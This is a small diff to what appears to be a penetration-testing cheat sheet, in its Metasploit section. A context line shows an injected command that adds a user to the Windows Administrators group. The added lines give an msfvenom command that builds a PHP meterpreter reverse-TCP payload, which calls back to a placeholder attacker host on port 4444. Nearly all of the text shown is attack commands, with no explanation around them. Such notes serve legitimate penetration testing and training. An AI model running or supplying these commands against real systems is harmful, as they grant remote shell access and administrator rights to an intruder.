@@ -1352,6 +1352,10 @@ Metasploit:
 
 `| net localgroup Administrators Test /Add`
 
+Send PHP reverse shell 
+
+`msfvenom -p php/meterpreter/reverse_tcp LHOST=[IP Address of Host Machine] LPORT=4444 -f raw`
+
 
 
 
